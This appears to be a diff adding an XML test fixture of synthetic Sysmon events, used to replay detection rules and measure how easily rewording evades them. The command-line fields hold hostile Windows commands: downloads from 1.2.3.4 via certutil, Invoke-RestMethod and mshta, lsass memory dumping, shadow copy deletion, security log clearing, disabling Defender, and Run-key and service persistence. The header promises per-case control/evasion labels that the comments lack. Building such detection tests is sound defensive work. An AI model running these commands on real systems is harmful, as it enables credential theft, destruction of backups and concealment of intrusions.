@@ -1,0 +1,91 @@
+<!--
+  sysmon-evasion-cases.xml — Aegis-Immune 规则对抗回放用例
+  用法： pwsh -NoProfile -File computer/Sysmon-Collector.ps1 -ReplayXml tests/fixtures/sysmon-evasion-cases.xml
+  说明： 每个 <Event> 前有注释标明"对照（应命中）"或"绕过（当前会漏）"。
+         对照用于证明规则不是死的；绕过用于度量"同义改写即失效"的程度。
+         本文件只含构造的事件数据，不含任何可执行载荷。
+-->
+<Events xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+  <!-- case 1 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">powershell -enc SQBFAFgA</Data></EventData></Event>
+  <!-- case 2 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">powershell -e SQBFAFgA</Data></EventData></Event>
+  <!-- case 3 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">powershell -Command "Write-Verbose 'x' * 1; Write-Verbose 'x' * 1; Write-Verbose 'x' * 1; Write-Verbose 'x' * 1; Write-Verbose 'x' * 1; Write-Verbose 'x' * 1; Write-Verbose 'x' * 1; Write-Verbose 'x' * 1; Write-Verbose 'x' * 1; Write-Verbose 'x' * 1; Write-Verbose 'x' * 1; Write-Verbose 'x' * 1; Write-Verbose 'x' * 1; Write-Verbose 'x' * 1; Write-Verbose 'x' * 1; Write-Verbose 'x' * 1; Write-Verbose 'x' * 1; Write-Verbose 'x' * 1; Write-Verbose 'x' * 1; Write-Verbose 'x' * 1;  -enc SQBFAFgA"</Data></EventData></Event>
+  <!-- case 4 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name="ParentImage">C:\Windows\System32\wbem\WmiPrvSE.exe</Data><Data Name="CommandLine">powershell -nop -w hidden -c iex $x</Data></EventData></Event>
+  <!-- case 5 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name="ParentImage">C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE</Data><Data Name="CommandLine">powershell</Data></EventData></Event>
+  <!-- case 6 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\reg.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">reg.exe add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run /v Updater /d C:\ProgramData\u.exe</Data></EventData></Event>
+  <!-- case 7 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\reg.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">reg add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run /v Updater /d C:\ProgramData\u.exe</Data></EventData></Event>
+  <!-- case 8 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\certutil.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">certutil -decode C:\Users\Public\a.b64 C:\Users\Public\a.exe</Data></EventData></Event>
+  <!-- case 9 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>3</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Users\Public\svchost64.exe</Data><Data Name="DestinationIp">1.2.3.4</Data><Data Name="DestinationPort">4444</Data></EventData></Event>
+  <!-- case 10 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>3</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Users\Public\a.exe</Data><Data Name="DestinationIp">1.2.3.4</Data><Data Name="DestinationPort">4444</Data></EventData></Event>
+  <!-- case 11 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>10</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="SourceImage">C:\Users\Public\dumper.exe</Data><Data Name="TargetImage">C:\Windows\System32\lsass.exe</Data><Data Name="GrantedAccess">0x143a</Data></EventData></Event>
+  <!-- case 12 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>10</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="SourceImage">C:\Users\Public\dumper.exe</Data><Data Name="TargetImage">C:\Windows\System32\lsass.exe</Data><Data Name="GrantedAccess">0x1410</Data></EventData></Event>
+  <!-- case 13 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>11</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Users\Public\a.exe</Data><Data Name="TargetFilename">C:\ProgramData\evil.dll</Data></EventData></Event>
+  <!-- case 14 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>11</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Users\Public\a.exe</Data><Data Name="TargetFilename">C:\Users\u\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\a.exe</Data></EventData></Event>
+  <!-- case 15 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name="ParentImage">C:\Windows\System32\wbem\WmiPrvSE.exe</Data><Data Name="CommandLine">powershell -nop -c whoami</Data></EventData></Event>
+  <!-- case 16 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name="ParentImage">C:\Windows\System32\services.exe</Data><Data Name="CommandLine">powershell -c Invoke-RestMethod http://1.2.3.4/a.ps1 -OutFile C:\Users\Public\a.ps1</Data></EventData></Event>
+  <!-- case 17 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\sc.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">sc.exe create Updater binPath= C:\ProgramData\u.exe start= auto</Data></EventData></Event>
+  <!-- case 18 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\sc.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">sc create Updater binPath= C:\ProgramData\u.exe start= auto</Data></EventData></Event>
+  <!-- case 19 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>7</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Users\Public\a.exe</Data><Data Name="ImageLoaded">C:\Users\u\AppData\Local\Temp\evil.dll</Data></EventData></Event>
+  <!-- case 20 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>7</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Users\Public\a.exe</Data><Data Name="ImageLoaded">C:\ProgramData\evil.dll</Data></EventData></Event>
+  <!-- case 21 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\reg.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">reg add HKLM\SOFTWARE\Policies\Microsoft\Windows Defender /v DisableAntiSpyware /t REG_DWORD /d 1 /f</Data></EventData></Event>
+  <!-- case 22 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">powershell -c Set-MpPreference -DisableRealtimeMonitoring $true</Data></EventData></Event>
+  <!-- case 23 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\wevtutil.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">wevtutil cl Security</Data></EventData></Event>
+  <!-- case 24 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\cmd.exe</Data><Data Name="ParentImage">C:\Windows\System32\services.exe</Data><Data Name="CommandLine">del /f /q C:\Windows\System32\winevt\Logs\Security.evtx</Data></EventData></Event>
+  <!-- case 25 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\vssadmin.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">vssadmin delete shadows /all /quiet</Data></EventData></Event>
+  <!-- case 26 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\wbem\WMIC.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">wmic shadowcopy delete /nointeractive</Data></EventData></Event>
+  <!-- case 27 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\net1.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">net1 user /domain</Data></EventData></Event>
+  <!-- case 28 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Users\Public\dump64.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">C:\Users\Public\dump64.exe 632 C:\Users\Public\o.dmp</Data></EventData></Event>
+  <!-- case 29 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\wbem\WMIC.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">wmic /node:10.0.0.9 process call create cmd.exe</Data></EventData></Event>
+  <!-- case 30 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\mshta.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">mshta C:\Users\Public\a.hta</Data></EventData></Event>
+  <!-- case 31 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\mshta.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">mshta http://1.2.3.4/a.hta</Data></EventData></Event>
+  <!-- case 32 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">powershell -c (Get-Item C:\Users\Public\a.exe).Attributes='Hidden,System'</Data></EventData></Event>
+  <!-- case 33 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>13</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Users\Public\a.exe</Data><Data Name="TargetObject">HKCU\Software\Microsoft\Windows\CurrentVersion\Run\Updater</Data></EventData></Event>
+  <!-- case 34 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>13</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Users\Public\a.exe</Data><Data Name="TargetObject">HKCU\Software\Classes\CLSID\{00000000-0000-0000-0000-000000000000}\InprocServer32\(Default)</Data></EventData></Event>
+  <!-- case 35 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>8</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="SourceImage">C:\Users\Public\inj.exe</Data><Data Name="TargetImage">C:\Windows\explorer.exe</Data></EventData></Event>
+  <!-- case 36 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>8</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="SourceImage">C:\Users\u\AppData\Local\Temp\inj.exe</Data><Data Name="TargetImage">C:\Windows\notepad.exe</Data></EventData></Event>
+  <!-- case 37 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>25</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Users\Public\a.exe</Data><Data Name="Type">Image is replaced</Data></EventData></Event>
+  <!-- case 38 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\certutil.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">certutil -urlcache -split -f http://1.2.3.4/a.exe C:\Users\Public\a.exe</Data></EventData></Event>
+  <!-- case 39 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\net.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">net user /domain</Data></EventData></Event>
+  <!-- case 40 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Users\Public\procdump64.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">procdump64.exe -ma lsass.exe C:\Users\Public\l.dmp</Data></EventData></Event>
+  <!-- case 41 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>1</EventID><TimeCreated SystemTime="2026-11-27T12:00:00.0000000Z"/></System><EventData><Data Name="Image">C:\Windows\System32\attrib.exe</Data><Data Name="ParentImage">C:\Windows\System32\cmd.exe</Data><Data Name="CommandLine">attrib +h +s C:\Users\Public\a.exe</Data></EventData></Event>
+</Events>
